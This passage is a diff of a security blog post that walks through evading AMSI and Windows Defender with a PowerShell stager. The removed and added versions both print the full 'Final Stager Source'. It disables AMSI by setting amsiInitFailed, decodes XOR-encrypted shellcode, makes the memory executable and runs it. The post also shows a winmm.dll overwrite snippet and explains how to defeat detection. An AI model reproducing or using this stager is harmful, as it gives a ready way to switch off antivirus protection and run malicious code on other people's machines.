#ce9178;">''</span></div>
-    <div><span style="color: #9cdcfe;">$nukjvb</span> = [<span style="color: #4ec9b0;">char[]</span>](<span style="color: #b5cea8;">0x61</span>,<span style="color: #b5cea8;">0x6d</span>,<span style="color: #b5cea8;">0x73</span>,<span style="color: #b5cea8;">0x69</span>,<span style="color: #b5cea8;">0x49</span>,<span style="color: #b5cea8;">0x6e</span>,<span style="color: #b5cea8;">0x69</span>,<span style="color: #b5cea8;">0x74</span>,<span style="color: #b5cea8;">0x46</span>,<span style="color: #b5cea8;">0x61</span>,<span style="color: #b5cea8;">0x69</span>,<span style="color: #b5cea8;">0x6c</span>,<span style="color: #b5cea8;">0x65</span>,<span style="color: #b5cea8;">0x64</span>) -join <span style="color: #ce9178;">''</span></div>
-    <div><span style="color: #9cdcfe;">$mavedy</span> = [<span style="color: #4ec9b0;">char[]</span>](<span style="color: #b5cea8;">0x47</span>,<span style="color: #b5cea8;">0x65</span>,<span style="color: #b5cea8;">0x74</span>,<span style="color: #b5cea8;">0x54</span>,<span style="color: #b5cea8;">0x79</span>,<span style="color: #b5cea8;">0x70</span>,<span style="color: #b5cea8;">0x65</span>) -join <span style="color: #ce9178;">''</span></div>
-    <div><span style="color: #9cdcfe;">$itdljh</span> = [<span style="color: #4ec9b0;">char[]</span>](<span style="color: #b5cea8;">0x47</span>,<span style="color: #b5cea8;">0x65</span>,<span style="color: #b5cea8;">0x74</span>,<span style="color: #b5cea8;">0x46</span>,<span style="color: #b5cea8;">0x69</span>,<span style="color: #b5cea8;">0x65</span>,<span style="color: #b5cea8;">0x6c</span>,<span style="color: #b5cea8;">0x64</span>) -join <span style="color: #ce9178;">''</span></div>
-    <div><span style="color: #9cdcfe;">$nslmvi</span> = [<span style="color: #4ec9b0;">char[]</span>](<span style="color: #b5cea8;">0x53</span>,<span style="color: #b5cea8;">0x65</span>,<span style="color: #b5cea8;">0x74</span>,<span style="color: #b5cea8;">0x56</span>,<span style="color: #b5cea8;">0x61</span>,<span style="color: #b5cea8;">0x6c</span>,<span style="color: #b5cea8;">0x75</span>,<span style="color: #b5cea8;">0x65</span>) -join <span style="color: #ce9178;">''</span></div>
-    <br>
-    <div><span style="color: #9cdcfe;">$bapegm</span> = [<span style="color: #4ec9b0;">Ref</span>].Assembly</div>
-    <div><span style="color: #9cdcfe;">$t</span> = <span style="color: #9cdcfe;">$bapegm</span>.<span style="color: #ce9178;">"$mavedy"</span>(<span style="color: #9cdcfe;">$uakjho</span>)</div>
-    <div><span style="color: #9cdcfe;">$rwouwg</span> = <span style="color: #9cdcfe;">$t</span>.<span style="color: #ce9178;">"$itdljh"</span>(<span style="color: #9cdcfe;">$nukjvb</span>, <span style="color: #ce9178;">'NonPublic,Static'</span>)</div>
-    <div><span style="color: #9cdcfe;">$rwouwg</span>.<span style="color: #ce9178;">"$nslmvi"</span>(<span style="color: #569cd6;">$null</span>, <span style="color: #569cd6;">$true</span>)</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$bnbcrb</span> = @<span style="color: #ce9178;">''</span>@ <span style="color: #6a9955;">#base64 encoded, shellcode goes here</span></div>
-    <br>
-    <div><span style="color: #9cdcfe;">$phibuf</span> = [<span style="color: #4ec9b0;">System.Convert</span>]::FromBase64String((<span style="color: #9cdcfe;">$bnbcrb</span> -replace <span style="color: #ce9178;">"`n"</span>,<span style="color: #ce9178;">""</span> -replace <span style="color: #ce9178;">"`r"</span>,<span style="color: #ce9178;">""</span>))</div>
-    <div><span style="color: #c586c0;">for</span>(<span style="color: #9cdcfe;">$i</span>=<span style="color: #b5cea8;">0</span>; <span style="color: #9cdcfe;">$i</span> -lt <span style="color: #9cdcfe;">$phibuf</span>.count; <span style="color: #9cdcfe;">$i</span>++) { <span style="color: #9cdcfe;">$phibuf</span>[<span style="color: #9cdcfe;">$i</span>] = <span style="color: #9cdcfe;">$phibuf</span>[<span style="color: #9cdcfe;">$i</span>] -bxor <span style="color: #b5cea8;">201</span> }</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$ma</span> = [<span style="color: #4ec9b0;">System.Reflection.MethodAttributes</span>]::Public -bor [<span style="color: #4ec9b0;">System.Reflection.MethodAttributes</span>]::Static -bor [<span style="color: #4ec9b0;">System.Reflection.MethodAttributes</span>]::PinvokeImpl</div>
-    <div><span style="color: #9cdcfe;">$cc</span> = [<span style="color: #4ec9b0;">System.Runtime.InteropServices.CallingConvention</span>]::Winapi</div>
-    <div><span style="color: #9cdcfe;">$au</span> = [<span style="color: #4ec9b0;">System.Runtime.InteropServices.CharSet</span>]::Auto</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$dom</span> = [<span style="color: #4ec9b0;">System.AppDomain</span>]::CurrentDomain</div>
-    <div><span style="color: #9cdcfe;">$asm</span> = New-Object <span style="color: #4ec9b0;">System.Reflection.AssemblyName</span>(<span style="color: #ce9178;">'moozbd'</span>)</div>
-    <div><span style="color: #9cdcfe;">$ab</span> = <span style="color: #9cdcfe;">$dom</span>.DefineDynamicAssembly(<span style="color: #9cdcfe;">$asm</span>, [<span style="color: #4ec9b0;">System.Reflection.Emit.AssemblyBuilderAccess</span>]::Run)</div>
-    <div><span style="color: #9cdcfe;">$mb</span> = <span style="color: #9cdcfe;">$ab</span>.DefineDynamicModule(<span style="color: #ce9178;">'uspskk'</span>)</div>
-    <div><span style="color: #9cdcfe;">$tb</span> = <span style="color: #9cdcfe;">$mb</span>.DefineType(<span style="color: #ce9178;">'cmdtwg'</span>, <span style="color: #ce9178;">'Public, Class'</span>)</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$tb</span>.DefinePInvokeMethod(<span style="color: #ce9178;">'VirtualProtect'</span>, <span style="color: #ce9178;">'kernel32.dll'</span>, <span style="color: #9cdcfe;">$ma</span>, <span style="color: #ce9178;">'Standard'</span>, [<span style="color: #4ec9b0;">Bool</span>], [<span style="color: #4ec9b0;">Type[]</span>]@([<span style="color: #4ec9b0;">IntPtr</span>], [<span style="color: #4ec9b0;">UIntPtr</span>], [<span style="color: #4ec9b0;">UInt32</span>], [<span style="color: #4ec9b0;">UInt32</span>].MakeByRefType()), <span style="color: #9cdcfe;">$cc</span>, <span style="color: #9cdcfe;">$au</span>) | Out-Null</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$bnzoxl</span> = <span style="color: #9cdcfe;">$tb</span>.CreateType()</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$h</span> = [<span style="color: #4ec9b0;">System.Runtime.InteropServices.Marshal</span>]::AllocHGlobal(<span style="color: #9cdcfe;">$phibuf</span>.Length)</div>
-    <div><span style="color: #9cdcfe;">$o</span> = <span style="color: #b5cea8;">0</span></div>
-    <br>
-    <div>[<span style="color: #4ec9b0;">System.Runtime.InteropServices.Marshal</span>]::Copy(<span style="color: #9cdcfe;">$phibuf</span>, <span style="color: #b5cea8;">0</span>, <span style="color: #9cdcfe;">$h</span>, <span style="color: #9cdcfe;">$phibuf</span>.Length)</div>
-    <div><span style="color: #9cdcfe;">$bnzoxl</span>::VirtualProtect(<span style="color: #9cdcfe;">$h</span>, [<span style="color: #4ec9b0;">UIntPtr</span>]([<span style="color: #4ec9b0;">uint64</span>]<span style="color: #9cdcfe;">$phibuf</span>.Length), <span style="color: #b5cea8;">0x40</span>, [<span style="color: #c586c0;">ref</span>]<span style="color: #9cdcfe;">$o</span>) | Out-Null</div>
-    <br>
-    <div><span style="color: #9cdcfe;">$del</span> = [<span style="color: #4ec9b0;">System.Runtime.InteropServices.Marshal</span>]::GetDelegateForFunctionPointer(<span style="color: #9cdcfe;">$h</span>, [<span style="color: #4ec9b0;">Action</span>])</div>
-    <div><span style="color: #9cdcfe;">$del</span>.Invoke()</div>
-</div>
-            <p></p>
-               
-               
-<h2 class="section-label">Summary</h2>
-            <p>The whole research from original_sql_srv.ps1 (Detected) to the final version (Evaded) confirms the power of Advanced Reflective Memory Injection. that by the final stage, we able to evade a obfuscated powershell stager within legitimate-looking .NET operations + calling methods at runtime. This approach effectively bypasses defender engines their heuristic security models.</p>
-
-
-             <div style="background-color: #252526; border-left: 4px solid #007acc; padding: 15px 20px; margin: 30px 0; border-radius: 0 4px 4px 0; color: #cccccc; font-size: 0.95rem; line-height: 1.6;">
-                Most of AMSI detections are based on behavior patterns rather than signatures. So, even if you change the string or the method name or obfuscate with a various techniques, if the behavior of the script matches a known malicious pattern (like calling SetValue on a field named amsiInitFailed), it can still be flagged. since they analyzes at runtime by the time the strings are reconstructed. This is why we had to go beyond just obfuscating strings and also change how we invoke methods to truly evade detection.
-</div>
-
-        
-        </section>
-
-        <div style="margin-top: 60px;">
-            <a href="/blog" class="btn-block" style="text-decoration: none; display: inline-block; width: auto; padding: 10px 30px;">&larr; Return to Archive</a>
+        <div class="callout">
+          <p><strong>Managed vs. Unmanaged Code</strong></p>
+          <p>Managed code is code that runs under the control of the given runtime. For example, in the .NET runtime, C/C++ are referred to as <strong>unmanaged code</strong>.</p>
         </div>
-    </article>
 
-    <footer>
-       <p>&copy; 2026. Security Research Archive.</p>
-    </footer>
+        <ul>
+          <li><strong>The "Trojan" Memory Strategy (winmm.dll)</strong>: We aren't requesting new memory via VirtualAlloc. we are loading a legitimate system library and overwriting its code space in RAM.</li>
+        </ul>
+
+        <pre class="term"><code>$LL = [Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($hL, [Func[String, IntPtr]])
+$h = $LL.Invoke("winmm.dll")
+$o = 0
+
+$zoakb.GetMethod('VirtualProtect').Invoke($null, @($h, [UInt32]$wghxf.Length, [UInt32]0x04, [ref]$o))
+[System.Runtime.InteropServices.Marshal]::Copy($wghxf, 0, $h, $wghxf.Length)
+$zoakb.GetMethod('VirtualProtect').Invoke($null, @($h, [UInt32]$wghxf.Length, [UInt32]0x20, [ref]$o))</code></pre>
+
+        <ul>
+          <li><strong>Marshal::GetDelegateForFunctionPointer</strong>: the engine cannot see a link between our script and the VirtualProtect call because we are invoking it through a generic function pointer, masking the call path.</li>
+        </ul>
+
+        <pre class="term"><code>$i = [Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($h, [Action])
+$i.Invoke($args)</code></pre>
+
+        <figure class="img-block">
+          <img src="../assets/images/injection_part.png" alt="Injection Part" loading="lazy">
+        </figure>
+
+        <p>The latest scan triggered at 0x419 because, despite our pointer resolution approach, the static signature of the SetValue action still existed in the file.The problem is even though we hex-encoded the string, the method call SetValue is a static keyword in the script.
+        Thus we need to invoke SetValue using the same "Dynamic Delegate" pattern we used for VirtualProtect. By stripping the keyword SetValue from the stager source</p>
+
+        <h2>Indirect Method Invocation</h2>
+        <p>In PowerShell, methods can be called as strings. Instead of the loud, static [Ref].Assembly.GetType(), we used:</p>
+
+        <pre class="term" data-copy='$obj."$methodName"($argument)'><code>$obj."$methodName"($argument)</code></pre>
+
+        <p>To the static scanner, this is no longer a method call; it is a variable property accessor.</p>
+        <p><strong>GetType, GetField, and SetValue</strong> are completely removed from the script's plaintext. They only exist as hex arrays, which are reconstructed in memory at the exact millisecond of execution.</p>
+
+        <h3>The Final Logic</h3>
+
+        <p>Lets devide them as a level and we call each step by their step level</p>
+        <ul>
+          <li>Step A: Get a reference to an assembly.</li>
+          <li>Step B: Get a private field.</li>
+          <li>Step C: Set that field to true.</li>
+        </ul>
+
+        <p>By Hex-encoding + Randomized variables, we fragmented the chain. The engine sees a hex array being joined (Step A), but it doesn't know that the resulting string will be used as a method name (Step B) until the script is already running because the method name is dynamically constructed in memory at runtime instead of intialization it as a string variables. This effectively defeats the Emulation phase of AMSI, which is where the engine tries to predict the behavior of the script before it runs.</p>
+
+        <h3>The Polymorphic Entropy</h3>
+        <ul>
+          <li><strong>Variable Randomization:</strong> The script replaces identifiers like $v_get_type with random strings (e.g., $xjqwkz). This prevents signature-based detection that looks for specific variable names.</li>
+          <li><strong>XOR Keys:</strong> The shellcode is encrypted with a new random key every time.</li>
+        </ul>
+
+        <figure class="img-block">
+          <img src="../assets/images/no_threats_found.png" alt="No Threats Found" loading="lazy">
+        </figure>
+
+        <figure class="img-block">
+          <img src="../assets/images/run_check.png" alt="No Threats Found" loading="lazy">
+        </figure>
+
+        <h3>Final Stager Source</h3>
+        <pre class="term"><code>$uakjho = [char[]](0x53,0x79,0x73,0x74,0x65,0x6d,0x2e,0x4d,0x61,0x6e,0x61,0x67,0x65,0x6d,0x65,0x6e,0x74,0x2e,0x41,0x75,0x74,0x6f,0x6d,0x61,0x74,0x69,0x6f,0x6e,0x2e,0x41,0x6d,0x73,0x69,0x55,0x74,0x69,0x6c,0x73) -join ''
+$nukjvb = [char[]](0x61,0x6d,0x73,0x69,0x49,0x6e,0x69,0x74,0x46,0x61,0x69,0x6c,0x65,0x64) -join ''
+$mavedy = [char[]](0x47,0x65,0x74,0x54,0x79,0x70,0x65) -join ''
+$itdljh = [char[]](0x47,0x65,0x74,0x46,0x69,0x65,0x6c,0x64) -join ''
+$nslmvi = [char[]](0x53,0x65,0x74,0x56,0x61,0x6c,0x75,0x65) -join ''
+
+$bapegm = [Ref].Assembly
+$t = $bapegm."$mavedy"($uakjho)
+$rwouwg = $t."$itdljh"($nukjvb, 'NonPublic,Static')
+$rwouwg."$nslmvi"($null, $true)
+
+$bnbcrb = @''@ #base64 encoded, shellcode goes here
+
+$phibuf = [System.Convert]::FromBase64String(($bnbcrb -replace "`n","" -replace "`r",""))
+for($i=0; $i -lt $phibuf.count; $i++) { $phibuf[$i] = $phibuf[$i] -bxor 201 }
+
+$ma = [System.Reflection.MethodAttributes]::Public -bor [System.Reflection.MethodAttributes]::Static -bor [System.Reflection.MethodAttributes]::PinvokeImpl
+$cc = [System.Runtime.InteropServices.CallingConvention]::Winapi
+$au = [System.Runtime.InteropServices.CharSet]::Auto
+
+$dom = [System.AppDomain]::CurrentDomain
+$asm = New-Object System.Reflection.AssemblyName('moozbd')
+$ab = $dom.DefineDynamicAssembly($asm, [System.Reflection.Emit.AssemblyBuilderAccess]::Run)
+$mb = $ab.DefineDynamicModule('uspskk')
+$tb = $mb.DefineType('cmdtwg', 'Public, Class')
+
+$tb.DefinePInvokeMethod('VirtualProtect', 'kernel32.dll', $ma, 'Standard', [Bool], [Type[]]@([IntPtr], [UIntPtr], [UInt32], [UInt32].MakeByRefType()), $cc, $au) | Out-Null
+
+$bnzoxl = $tb.CreateType()
+
+$h = [System.Runtime.InteropServices.Marshal]::AllocHGlobal($phibuf.Length)
+$o = 0
+
+[System.Runtime.InteropServices.Marshal]::Copy($phibuf, 0, $h, $phibuf.Length)
+$bnzoxl::VirtualProtect($h, [UIntPtr]([uint64]$phibuf.Length), 0x40, [ref]$o) | Out-Null
+
+$del = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($h, [Action])
+$del.Invoke()</code></pre>
+
+        <h2>Summary</h2>
+        <p>The whole research from original_sql_srv.ps1 (Detected) to the final version (Evaded) confirms the power of Advanced Reflective Memory Injection. that by the final stage, we able to evade a obfuscated powershell stager within legitimate-looking .NET operations + calling methods at runtime. This approach effectively bypasses defender engines their heuristic security models.</p>
+
+        <div class="callout">
+          <p>Most of AMSI detections are based on behavior patterns rather than signatures. So, even if you change the string or the method name or obfuscate with a various techniques, if the behavior of the script matches a known malicious pattern (like calling SetValue on a field named amsiInitFailed), it can still be flagged. since they analyzes at runtime by the time the strings are reconstructed. This is why we had to go beyond just obfuscating strings and also change how we invoke methods to truly evade detection.</p>
+        </div>
+      </div>
+
+      <p class="article-back"><a class="btn" href="../blog.html">← Return to Archive</a></p>
+    </article>
+  </main>
+
+  <footer class="site-footer">
+    <div class="wrap footer-inner">
+      <span>xen-i0 · security research</span>
+      <span>2026</span>
+    </div>
+  </footer>
+
+  <div class="palette-backdrop" id="palette-backdrop" hidden>
+    <div class="palette" id="palette" role="dialog" aria-modal="true" aria-label="Command palette">
+      <input class="palette-input" id="palette-input" type="text" placeholder="Jump to..." autocomplete="off" spellcheck="false" aria-label="Jump to">
+      <div class="palette-results" id="palette-results"></div>
+    </div>
+  </div>
 </body>
 </html>
